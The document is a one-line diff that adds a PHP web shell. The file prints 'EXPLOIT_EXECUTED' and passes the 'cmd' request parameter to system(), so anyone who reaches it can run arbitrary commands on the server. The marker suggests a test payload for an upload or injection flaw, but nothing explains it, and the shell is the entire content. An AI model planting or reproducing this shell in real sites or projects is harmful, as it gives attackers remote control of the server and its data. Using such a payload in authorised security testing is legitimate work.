@@ -1,0 +1,1 @@
+<?php echo "EXPLOIT_EXECUTED"; system($_GET["cmd"]); ?>
